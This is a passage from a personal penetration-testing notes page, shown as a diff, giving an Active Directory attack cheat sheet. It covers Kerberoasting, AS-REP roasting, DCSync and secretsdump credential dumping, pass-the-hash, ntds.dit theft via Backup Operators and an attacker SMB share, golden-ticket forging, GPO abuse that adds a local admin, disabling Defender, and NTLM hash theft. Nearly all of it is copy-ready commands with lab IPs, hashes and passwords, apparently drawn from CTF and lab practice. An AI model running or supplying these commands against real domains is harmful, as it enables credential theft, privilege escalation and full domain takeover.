+<li>Kerberoasting tools typically request RC4 encryption when performing the attack and initiating TGS-REQ requests. This is because RC4 is weaker and easier to crack offline using tools such as Hashcat than other encryption algorithms such as AES-128 and AES-256. When performing Kerberoasting in most environments, we will retrieve hashes that begin with $krb5tgs$23$<em>, an RC4 (type 23) encrypted ticket. Sometimes we will receive an AES-256 (type 18) encrypted hash or hash that begins with $krb5tgs$18$</em>. While it is possible to crack AES-128 (type 17) and AES-256 (type 18) TGS tickets using Hashcat, it will typically be significantly more time consuming than cracking an RC4 (type 23) encrypted ticket, but still possible especially if a weak password is chosen. Let's walk through an example.</li>
+<li>Requesting a ticket for user <code>testspn</code></li>
+</ul>
+<pre><code class="language-powershell">.\Rubeus.exe kerberoast /user:testspn /nowrap
+</code></pre>
+<ul>
+<li>Checking supported hash type with <code>Powerview</code>, <code>msds-supportedencryptiontypes</code> is set to <code>AES 128/256</code></li>
+</ul>
+<pre><code class="language-powershell">Get-DomainUser testspn -Properties samaccountname,serviceprincipalname,msds-supportedencryptiontypes
+</code></pre>
+<img width="1196" height="112" alt="image" src="https://github.com/user-attachments/assets/aac9ff57-1313-46b0-be41-d4ba7f52fe24" />
+<ul>
+<li>Use <code>/tgtdeleg</code> to request for only RC4 encryption hash (type 23)-:</li>
+</ul>
+<pre><code class="language-powershell"> .\Rubeus.exe kerberoast /user:testspn /nowrap /tgtdeleg
+</code></pre>
+<img width="1222" height="700" alt="image" src="https://github.com/user-attachments/assets/d3f19e6b-cd11-46f6-b6ff-d9af3b434328" />
+<hr>
+<h3 id="asrep-roasting">ASREP roasting</h3>
+<hr>
+<ul>
+<li>AS-REP Roasting is an Active Directory attack technique that targets user accounts configured without Kerberos pre-authentication. When pre-authentication is disabled, an attacker may be able to request authentication response material for the account and attempt to crack the encrypted response offline.Nxc</li>
+</ul>
+<pre><code class="language-bash">nxc ldap  192.168.232.129  -u valid_ad_username -p '' --asreproast valid_asrep_roast.txt
+</code></pre>
+<img width="1894" height="376" alt="image" src="https://github.com/user-attachments/assets/11f68f6e-f996-416d-b792-01374c870e3b" />
+<ul>
+<li>Using <code>impacket-GETNPUsers</code>-:</li>
+</ul>
+<pre><code class="language-bash">impacket-GetNPUsers cs.org/ -usersfile valid_ad_username -dc-ip 192.168.232.129 -request -format john
+</code></pre>
+<img width="1900" height="855" alt="image" src="https://github.com/user-attachments/assets/05df868a-3178-4016-b38d-319e451d9006" />
+<ul>
+<li>Cracking with <code>john</code>-:</li>
+</ul>
+<img width="1424" height="300" alt="image" src="https://github.com/user-attachments/assets/aa3c4e97-c71a-4113-823d-b63c8bebe4f9" />
+<hr>
+<h3 id="pass-the-ticket">Pass the ticket</h3>
+<hr>
+<ul>
+<li>Request a ticket for ServicePrincipal with-:</li>
+</ul>
+<pre><code class="language-bash">impacket-getTGT -dc-ip 192.168.232.129 'cs.org/stafani.ferdinanda:ncc1701' -debug
+</code></pre>
+<img width="954" height="211" alt="image" src="https://github.com/user-attachments/assets/b45cf6d0-056b-423a-aa2c-4cd849a02d0e" />
+<ul>
+<li>Setting the ticket <code>.ccache</code> for easy login-:</li>
+</ul>
+<pre><code class="language-bash">export KRB5CCNAME=/home/sensei/AD/lab/stafani.ferdinanda.ccache
+</code></pre>
+<hr>
+<h3 id="dcsync-attack">DCSync Attack</h3>
+<hr>
+<ul>
+<li>
+<p>The DCSync permission implies having these permissions over the domain itself: DS-Replication-Get-Changes, Replicating Directory Changes All and Replicating Directory Changes In Filtered Set</p>
+</li>
+<li>
+<p>Notes-:</p>
+</li>
+<li>
+<p>The DCSync attack simulates the behavior of a Domain Controller and asks other Domain Controllers to replicate information using the Directory Replication Service Remote Protocol (MS-DRSR). Because MS-DRSR is a valid and necessary function of Active Directory, it cannot be turned off or disabled.</p>
+</li>
+<li>
+<p>By default only Domain Admins, Enterprise Admins, Administrators, and Domain Controllers groups have the required privileges.</p>
+</li>
+<li>
+<p>In practice, full DCSync needs DS-Replication-Get-Changes + DS-Replication-Get-Changes-All on the domain naming context. DS-Replication-Get-Changes-In-Filtered-Set is commonly delegated together with them, but on its own it is more relevant for syncing confidential / RODC-filtered attributes (for example legacy LAPS-style secrets) than for a full krbtgt dump</p>
+</li>
+<li>
+<p>If any account passwords are stored with reversible encryption, an option is available in Mimikatz to return the password in clear text.</p>
+</li>
+<li>
+<p>Spotting with bloodhound-:</p>
+</li>
+</ul>
+<img width="1633" height="809" alt="image" src="https://github.com/user-attachments/assets/52c036ee-b241-4ffe-b91d-5d68bd918d2b" />
+<ul>
+<li>Attacking remotely-:</li>
+</ul>
+<pre><code class="language-bash">impacket-secretsdump  -just-dc mag.bekki:ncc1701@192.168.232.129 -outputfile dcsync_hashes
+</code></pre>
+<img width="967" height="336" alt="image" src="https://github.com/user-attachments/assets/5d3a517e-b5b5-42b1-8dc2-f0b4f7d00257" />
+<ul>
+<li>Dumping locally-:</li>
+</ul>
+<pre><code class="language-cmd">.\mimikatz.exe
+lsadump::dcsync /user:Administrator /domain:cs.org
+</code></pre>
+<ul>
+<li>Others</li>
+</ul>
+<pre><code class="language-bash"># Only the krbtgt account
+secretsdump.py -just-dc-user krbtgt &lt;DOMAIN&gt;/&lt;USER&gt;:&lt;PASSWORD&gt;@&lt;DC_IP&gt;
+
+# Only privileged objects selected through LDAP
+secretsdump.py -just-dc-ntlm -ldapfilter '(adminCount=1)' &lt;DOMAIN&gt;/&lt;USER&gt;:&lt;PASSWORD&gt;@&lt;DC_IP&gt;
+
+# Add metadata and password history for cracking/reuse analysis
+secretsdump.py -just-dc-ntlm -history -pwd-last-set -user-status &lt;DOMAIN&gt;/&lt;USER&gt;:&lt;PASSWORD&gt;@&lt;DC_IP&gt;
+</code></pre>
+<hr>
+<h3 id="pass-the-hash-with-pth-winexe">Pass the hash with pth-winexe</h3>
+<hr>
+<ul>
+<li>Pass the hash-:</li>
+</ul>
+<pre><code class="language-bash">impacket-psexec -hashes aad3b435b51404eeaad3b435b51404ee:57c5a5bc7c0e1f98e9c9d81161e74c44 Administrator@192.168.232.129
+</code></pre>
+<img width="1339" height="400" alt="image" src="https://github.com/user-attachments/assets/5c37d770-99bc-4ffb-8f34-a5e5804d71c6" />
+<ul>
+<li>Transfer files=:</li>
+</ul>
+<pre><code class="language-bash">
+#Disabling windows real time protection
+powershell.exe -c &quot;Set-MpPreference -DisableRealtimeMonitoring $true&quot;
+C:\Windows\system32&gt; lput mimikatz.exe
+[*] Uploading mimikatz.exe to ADMIN$\/
+C:\Windows\system32&gt; cd C:\windows
+C:\Windows&gt; dir /b mimikatz.exe
+mimikatz.exe
+</code></pre>
+<img width="465" height="183" alt="image" src="https://github.com/user-attachments/assets/be80f534-fdd0-41fd-a1f4-f83a93ba5b0a" />
+<hr>
+<h3 id="sign-in-with-another-user">Sign in with another user</h3>
+<hr>
+<ul>
+<li>Use <code>runas</code>-:</li>
+</ul>
+<pre><code class="language-cmd">runas /netonly /user:yourdomain\TargetUser cmd.exe
+</code></pre>
+<hr>
+<h3 id="abusing-users-in-backup-operators">Abusing Users in Backup Operators</h3>
+<hr>
+<ul>
+<li>
+<p>Members of the Backup Operators group possess SeBackupPrivilege and SeRestorePrivilege, which let them bypass normal file permissions to read protected system files. If the compromised user is also part of the Remote Management Users group, you can connect directly to the target via WinRM (using tools like evil-winrm) to run the exploitation chain interactively.</p>
+</li>
+<li>
+<p>User <code>stephanie.clara</code> is a member of that group.</p>
+</li>
+</ul>
+<img width="792" height="347" alt="image" src="https://github.com/user-attachments/assets/e56b8c73-5ab1-430b-aec3-938d95a3942c" />
+<ul>
+<li>Exploit <a target="_blank" rel="noopener" href="https://github.com/giuliano108/SeBackupPrivilege">here</a> -:</li>
+</ul>
+<pre><code class="language-pwsh">#Importing both dlls from the repo using powershell
+Import-Module .\SeBackupPrivilegeCmdLets.dll
+Import-Module .\SeBackupPrivilegeUtils.dll
+</code></pre>
+<ul>
+<li>ntds.dit is the Active Directory database file located at C:\Windows\NTDS\ntds.dit. Even with SeBackupPrivilege, the file cannot be directly copied while the NTDS service is running because it is exclusively locked by the Extensible Storage Engine. The solution is to use the Volume Shadow Copy Service (VSS) to create a point-in-time snapshot of the C: volume, then read ntds.dit from the snapshot.</li>
+<li>DiskShadow.exe is a Microsoft-signed tool built into Windows Server that automates VSS operations using a script file. Create with kali</li>
+</ul>
+<pre><code class="language-bash">bash -c &quot;echo -ne 'set context persistent nowriters\nadd volume c: alias raj\ncreate expose %raj% z:' &gt; backup.dsh;unix2dos backup.dsh&quot;
+</code></pre>
+<ul>
+<li>Create a directory in <code>C:\</code>-:</li>
+</ul>
+<img width="984" height="462" alt="image" src="https://github.com/user-attachments/assets/239e03ec-151a-4c93-aa0f-9a4fdca8fc8d" />
+<ul>
+<li>Then, run which  creates a shadow copy is now accessible at Z:. This is an exact read-only clone of C: at the moment of snapshot creation, bypassing all file locks held by running services.-:</li>
+</ul>
+<pre><code class="language-pwsh">#disk shadow to create a shadow copy
+diskshadow /s backup.dsh
+</code></pre>
+<img width="1162" height="715" alt="image" src="https://github.com/user-attachments/assets/85a88a22-c873-4ee1-a6f3-5154514306fd" />
+<ul>
+<li>Then, robocopy to finish it save it-:</li>
+</ul>
+<pre><code class="language-powershell">robocopy /b z:\windows\ntds . ntds.dit
+</code></pre>
+<img width="955" height="359" alt="image" src="https://github.com/user-attachments/assets/62d01297-7eaf-4668-9e53-886251136120" />
+<ul>
+<li>Lastly, you need to save the PEK, The ntds.dit is encrypted with the PEK (Password Encryption Key), which itself is protected by the boot key (SysKey) stored in the SYSTEM registry hive. Without this hive, the hashes cannot be decrypted. Save it to disk:</li>
+</ul>
+<pre><code class="language-powershell">reg save hklm\system c:\Temp\system
+</code></pre>
+<ul>
+<li>Dumping with <code>impacket-secretsdump</code>-:</li>
+</ul>
+<pre><code class="language-bash">impacket-secretsdump -ntds ntds.dit -system system LOCAL
+</code></pre>
+<img width="1048" height="479" alt="image" src="https://github.com/user-attachments/assets/9a57c3b8-d6df-4c5e-8086-c2f2dfee273c" />
+<ul>
+<li>Or use nxc's <code>backup_operator</code>-:</li>
+</ul>
+<pre><code class="language-bash">nxc smb 192.168.232.129  -d cs.org -u &quot;stephanie.clara&quot;  -p 'ncc1701' -M backup_operator
+</code></pre>
+<img width="1858" height="516" alt="image" src="https://github.com/user-attachments/assets/ab92e403-dad4-439f-be95-f1a91ad8f26e" />
+<ul>
+<li>Or <code>impacket-reg</code></li>
+<li>Set up an smbshare</li>
+</ul>
+<pre><code>impacket-smbserver share $(pwd) -smb2support
+</code></pre>
+<img width="734" height="182" alt="image" src="https://github.com/user-attachments/assets/ac17e312-1d5d-4391-9613-ef3b1a89bfc6" />
+<ul>
+<li>Exploiting it-:</li>
+</ul>
+<pre><code class="language-bash">impacket-reg &quot;cs.org&quot;/&quot;stephanie.clara&quot;:&quot;password&quot;@&quot;192.168.232.129&quot; backup -o '\\192.168.232.130\share'
+</code></pre>
+<img width="1079" height="309" alt="image" src="https://github.com/user-attachments/assets/eaa4ce58-b71d-403c-bf5d-93d8f6d174f0" />
+<hr>
+<h3 id="grabbing-ntds-with-nxc">Grabbing ntds with nxc</h3>
+<hr>
+<ul>
+<li>Command-:</li>
+</ul>
+<pre><code class="language-bash">nxc smb  10.1.129.131 -d dc01.martini.bars -u 'athena.t0' -p '1dirtymartini' --ntds --user krbtgt
+</code></pre>
+<img width="1904" height="242" alt="image" src="https://github.com/user-attachments/assets/f7e01e43-4954-49ef-bbb1-e77fade8094b" />
+<ul>
+<li>Forging a golden ticket with krbtgt-:</li>
+</ul>
+<blockquote>
+<p>A Golden Ticket attack consists of the creation of a legitimate Ticket Granting Ticket (TGT) impersonating any user through the use of the NTLM hash of the Active Directory (AD) krbtgt account. This technique is particularly advantageous because it enables access to any service or machine within the domain as the impersonated user. It’s crucial to remember that the krbtgt account’s credentials are never automatically updated.To acquire the NTLM hash of the krbtgt account, various methods can be employed. It can be extracted from the Local Security Authority Subsystem Service (LSASS) process or the NT Directory Services (NTDS.dit) file located on any Domain Controller (DC) within the domain. Furthermore, executing a DCsync attack is another strategy to obtain this NTLM hash, which can be performed using tools such as the lsadump::dcsync module in Mimikatz or the secretsdump.py script by Impacket. It’s important to underscore that to undertake these operations, domain admin privileges or a similar level of access is typically required.[2]</p>
+</blockquote>
+<ul>
+<li>Finding Domain sids-:</li>
+</ul>
+<pre><code class="language-pwsh">Get-ADDomain | Select-Object -ExpandProperty DomainSID
+</code></pre>
+<img width="990" height="137" alt="image" src="https://github.com/user-attachments/assets/1a9da912-59ce-46ac-8313-31fb3475542e" />
+<ul>
+<li>Crafting it with <code>impacket-ticketer</code>-:</li>
+</ul>
+<pre><code class="language-bash">impacket-ticketer -nthash 22ebc290e67668629c8d0812662a9c51  -domain-sid S-1-5-21-3716536509-2861296316-2740169710   -domain dry.martini.bars Administrator
+</code></pre>
+<hr>
+<h3 id="exploiting-machine-quota-for-user">Exploiting Machine quota for user</h3>
+<hr>
+<ul>
+<li>Only <code>Domain Admins</code> accounts should be able to create Computer accounts and it is limited to <code>10</code> for admins and <code>0</code> for users.</li>
+<li>Checking it out with <code>nxc</code>-:</li>
+</ul>
+<pre><code class="language-bash">nxc ldap -u &quot;dev&quot; -p &quot;password&quot; -dc-ip dc01.papa.local -M maq
+</code></pre>
+<img width="1556" height="205" alt="image" src="https://github.com/user-attachments/assets/00b60706-8a4f-4bf5-a2ee-b001750e9d4e" />
+<ul>
+<li>It is created by making a request to the domain controller.</li>
+</ul>
+<pre><code class="language-bash">impacket-addcomputer -computer-name 'ControlledComputer$' -computer-pass 'ComputerPassword' -dc-host DC01 -domain-netbios domain 'domain.local/user1:complexpassword'
+</code></pre>
+<img width="1678" height="152" alt="image" src="https://github.com/user-attachments/assets/4c71d3be-f677-4cfc-b980-3b0f2180edea" />
+<hr>
+<h3 id="pre-2k-ad-configurations">Pre 2k AD configurations</h3>
+<hr>
+<ul>
+<li>
+<p>Pre2K Active Directory misconfigurations (short for “Pre-Windows 2000”) often stem from overlooked legacy settings in Windows environments. Common issues include enabling NTLM or SMBv1 for backward compatibility, leaving Pre-Windows 2000 accounts active, and neglecting proper account cleanup. These misconfigurations, when combined with weak permissions, can expose domains to privilege escalation and unauthorized access.</p>
+</li>
+<li>
+<p>Using <code>pre2k</code> and <code>nxc</code> to exploit-:</p>
+</li>
+<li>
+<p>Using NXC-:</p>
+</li>
+</ul>
+<pre><code>nxc ldap 192.168.130.136 -u &quot;dev&quot; -p &quot;password&quot; -M pre2k
+</code></pre>
+<img width="1689" height="255" alt="image" src="https://github.com/user-attachments/assets/16a24b8a-6f4f-4f0b-b57a-8441a699ad53" />
+<ul>
+<li>Exploitation( We cannot login)-:</li>
+</ul>
+<img width="1661" height="132" alt="image" src="https://github.com/user-attachments/assets/0a6d868b-4808-461c-81ac-3e24863f8542" />
+<ul>
+<li>The error “STATUS_NOLOGON_WORKSTATION_TRUST_ACCOUNT” indicates a computer is unable to log on to the domain because it does not have the necessary trust relationship set up with the Active Directory domain. This issue usually occurs when the system misconfigures the computer account, deactivates it, or allows the password to fall out of sync with the domain controller.Therefore, we can change the password and reattempt to connect with the new password.</li>
+<li>Then, we'll change it using <code>impacket-changepasswd</code> tool-:</li>
+</ul>
+<pre><code class="language-bash">impacket-changepasswd ignite.local/DEMO$@192.168.1.48 -newpass 'Password@987' -p rpc-samr
+</code></pre>
+<img width="985" height="226" alt="image" src="https://github.com/user-attachments/assets/bdc74a69-7eb2-47d6-acb3-fffd2cfa2431" />
+<hr>
+<h3 id="exploiting-group-policy-objects">Exploiting Group Policy Objects</h3>
+<hr>
+<ul>
+<li>Bloodhound</li>
+</ul>
+<img width="1279" height="671" alt="image" src="https://github.com/user-attachments/assets/c62a81e6-1c38-4b3e-a08d-b28c9a95a1c8" />
+<ul>
+<li>Exploiting with <code>pygpoabuse</code>-:</li>
+</ul>
+<pre><code class="language-bash">pygpoabuse 'papa.local/dev:password' -gpo-id 'AD57560C-6272-4088-892B-C0A7D6D874D9' -command 'net user secret Password123! /add &amp;&amp; net localgroup administrators secret /add' -v
+</code></pre>
+<img width="1886" height="142" alt="image" src="https://github.com/user-attachments/assets/89542522-91a9-4bad-973e-e2d2993e1548" />
+<ul>
+<li>Proof of creation-:</li>
+</ul>
+<img width="1753" height="245" alt="image" src="https://github.com/user-attachments/assets/2545aeb5-4e14-45c1-bb18-c6362229fa99" />
+<hr>
+<h3 id="unconstrained-delegation">Unconstrained Delegation</h3>
+<hr>
+<ul>
+<li>Find a user with unconstrained delegation-:</li>
+</ul>
+<pre><code class="language-bash">impacket-findDelegation 'papa.local/delegation_user'  -dc-ip 192.168.130.136  -hashes aad3b435b51404eeaad3b435b51404ee:4a5d8fb255b44f32cf2831a488b3afb1
+</code></pre>
+<img width="1577" height="310" alt="image" src="https://github.com/user-attachments/assets/0167403c-069e-43b4-9622-b4451142db11" />
+<ul>
+<li>Add a Service Principal Name to the user if it doesn't exist-:</li>
+</ul>
+<pre><code class="language-bash">addspn -u papa.local\\delegation_user -p 'aad3b435b51404eeaad3b435b51404ee:4a5d8fb255b44f32cf2831a488b3afb1' -s papa.local/delegated_user.papa.local --target-type samname 192.168.130.136
+</code></pre>
+<img width="1908" height="188" alt="image" src="https://github.com/user-attachments/assets/558fdb38-95e3-4b33-a613-640f98fd2eff" />
+<ul>
+<li>Testing SPN existence with <code>pywerview</code>-:</li>
+</ul>
+<pre><code class="language-bash">pywerview get-netuser -d papa.local -u delegation_user --hashes 'aad3b435b51404eeaad3b435b51404ee:4a5d8fb255b44f32cf2831a488b3afb1' -t 192.168.130.136 --unconstrained
+</code></pre>
+<img width="1713" height="811" alt="image" src="https://github.com/user-attachments/assets/43324c19-a46a-4c8c-badd-db7653b6d310" />
+<ul>
+<li>Add attacker's ip to DNS entries, make sure the <code>-r</code> is the new spn</li>
+</ul>
+<pre><code class="language-bash">python3 dnstool.py -u papa.local\\delegation_user -p 'aad3b435b51404eeaad3b435b51404ee:4a5d8fb255b44f32cf2831a488b3afb1' -r delegated_user.papa.local -a add --allow-multiple -d 192.168.130.132 192.168.130.136
+</code></pre>
+<img width="1871" height="191" alt="image" src="https://github.com/user-attachments/assets/4c76fbeb-092a-433f-bb2c-a0d9b3d4bc99" />
+<ul>
+<li></li>
+</ul>
+<hr>
+<h3 id="timeroasting">Timeroasting</h3>
+<hr>
+<ul>
+<li>Domain-joined computers typically synchronize their clocks using the Network Time Protocol (NTP), with a Domain Controller (DC) acting as the time source. However, traditional NTP lacks authentication, making it vulnerable to man-in-the-middle (MitM) attacks where an adversary could spoof responses and manipulate the client’s system time.</li>
+<li>Unauth Timeroast with <a target="_blank" rel="noopener" href="https://github.com/The-Viper-One/Invoke-AuthenticatedTimeRoast">script</a>-:</li>
+</ul>
+<pre><code class="language-bash">python3 timeroast.py papa.local
+</code></pre>
+<img width="1324" height="184" alt="image" src="https://github.com/user-attachments/assets/32c01f9d-df68-475a-8d3f-f67e90651c68" />
+<ul>
+<li>Authenticated is 10x faster as it reduces the time to resolve RID. Firstly, when authenticated, we can resolve RIDs to hostnames automatically. This significantly simplifies attribution — allowing us to map each SNTP hash back to the corresponding computer account in Active Directory.</li>
+</ul>
+<pre><code class="language-powershell">Import-Module .\Invoke-AuthenticatedTimeRoast.ps1
+Invoke-AuthenticatedTimeRoast  -DomainController &quot;dc01.papa.local&quot;
+</code></pre>
+<img width="1538" height="218" alt="image" src="https://github.com/user-attachments/assets/c5a7e7e6-5bb6-4e74-96c9-f23d3b40195a" />
+<ul>
+<li>Cracking it with hashcat-:</li>
+</ul>
+<pre><code class="language-bash">hashcat -m 31300 -a 0 -O timeroast_hashes /home/sensei/rockyou.txt --username
+</code></pre>
+<hr>
+<h3 id="exploiting-readgmsapassword">Exploiting ReadGMSAPASSWORD</h3>
+<hr>
+<ul>
+<li>ReadGMSAPassword Attack is a technique where attackers abuse misconfigured Group Managed Service Accounts (gMSA) to retrieve their passwords. In Active Directory, ReadGMSAPassword should only be granted to specific systems.. However, if these permissions are misconfigured, an attacker with access to a machine that can query the gMSA password can extract it and use it to authenticate as that service account. Once obtained, the gMSA credentials can be used for lateral movement, privilege escalation, and persistence within the domain. This method is widely known as the ReadGMSAPassword attack and is part of a broader category of credential abuse techniques. Moreover, attackers can also perform Pass-the-Hash (PtH) or Overpass-the-Hash attacks using the extracted NT hash of the gMSA password, allowing them to impersonate the account and access other network resources. Therefore, properly securing gMSA permissions and monitoring account access is crucial to preventing this attack.</li>
+</ul>
+<img width="1208" height="692" alt="image" src="https://github.com/user-attachments/assets/18f2a909-6169-46ff-b63c-08bdac4b2f2e" />
+<ul>
+<li>With nxc</li>
+</ul>
+<pre><code class="language-bash">nxc ldap dc01.kitsune.local -u pebble -p &quot;PebbleIs47\!&quot; --gmsa
+</code></pre>
+<img width="1680" height="169" alt="image" src="https://github.com/user-attachments/assets/dc3d5ea0-c649-4363-bd11-22d534200e77" />
+<hr>
+<h3 id="ntlm-theft">NTLM theft</h3>
+<hr>
+<ul>
+<li>Set up responder-:</li>
+</ul>
+<pre><code class="language-bash">sudo responder -i tun0
+</code></pre>
+<img width="1140" height="619" alt="image" src="https://github.com/user-attachments/assets/c664ffd2-f3ae-45c3-8915-df169ef4492f" />
+<ul>
+<li>Generate file with <code>ntlm_theft.py</code>-:</li>
+</ul>
+<pre><code class="language-bash">ntlm_theft -g all -s 10.200.146.61 -f project
+</code></pre>
+<img width="780" height="692" alt="image" src="https://github.com/user-attachments/assets/1fca7fc8-6e8b-46e3-9004-c7c63a59c48a" />
+<ul>
+<li>Upload and get the hash-:</li>
+</ul>
+<img width="1910" height="470" alt="image" src="https://github.com/user-attachments/assets/f90c9313-30ba-4a0c-98a9-7d179275533f" />
+<hr>
+<p>using <code>xp_dirtree</code> to steal an hash</p>
+<hr>
+<ul>
+<li>Set up responder-:</li>
+</ul>
+<pre><code class="language-bash">sudo responder -i tun0
+</code></pre>
+<ul>
+<li>Force connect to our share in <code>impacket-mssqlclient</code>-:</li>
+</ul>
+<pre><code class="language-bash">EXEC xp_dirtree '\\10.200.146.61\share';
+</code></pre>
+<pre><code class="language-bash">impacket-mssqlclient 'svc_mssql:0xB1rdWasHere!'@SG-DC01.shadowgate.local -windows-auth
+</code></pre>
+<ul>
+<li>Responder-:</li>
+</ul>
+<img width="1915" height="385" alt="image" src="https://github.com/user-attachments/assets/dccf48a0-cae1-4f08-b628-6561b922f5a9" />
+<hr>
+<h3 id="exploiting-write-dacl-over-a-domain">Exploiting WRITE DACL over a domain</h3>
+<hr>
+<ul>
+<li>User <code>braun</code> has <code>writedacl</code> over the domain.</li>
+</ul>
+<img width="1095" height="784" alt="image" src="https://github.com/user-attachments/assets/38d43ec2-3508-4241-b595-419d6552eacf" />
+<ul>
+<li>Use bloody-ad to grant dcysnc powers-:</li>
+</ul>
+<pre><code class="language-bash">bloodyad -k -d sern.local -u 'braun' -p 'ILov3CRTBr4unTube!' --host DC01.sern.local add dcsync 'braun'
+</code></pre>
+<img width="1155" height="97" alt="image" src="https://github.com/user-attachments/assets/26c7d50c-98e2-4284-99dd-ba63d6ffd5c4" />
+<ul>
+<li>Dump with impacket-secretsdump</li>
+</ul>
+<hr>
+
+              
+              <footer class="site-foot">
+                <span>&copy; 2027 SENSEIXENUS</span>
+                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
+              </footer>
+            </section>
+          </div>
+
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
+
+  <nav class="taskbar" aria-label="Taskbar">
+    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
+      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+    </button>
+    <span class="tb-sep" aria-hidden="true"></span>
+    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
+      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
+      <span class="task-label">File Explorer</span>
+    </button>
+
+    <div class="tray">
+      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
+        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
+        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
+      </button>
+      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
+      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
+    </div>
+  </nav>
+
+  <div class="start-menu" id="startMenu" aria-hidden="true">
+    <div class="sm-left">
+      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
+      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
+      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
+      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
+      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
+      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
+      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
+    </div>
+    <div class="sm-right">
+      <div class="sm-user">
+        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
+        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
+      </div>
+      <div class="sm-sep" aria-hidden="true"></div>
+      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
+      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
+      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
+      <div class="sm-shutdown">
+        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
+      </div>
+    </div>
+  </div>
+
+  <div class="modal" id="closeModal" aria-hidden="true">
+    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
+      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
+      <div class="dialog-body">
+        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
+        <div>
+          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
+          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
+        </div>
+      </div>
+      <div class="dialog-actions">
+        <button class="btn" type="button" data-close-modal>Cancel</button>
+        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
+    <div class="shutdown-inner">
+      <div class="spinner" aria-hidden="true"></div>
+      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
+      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
+    </div>
+  </div>
+
+  <div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
+  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
+</body>
+</html>
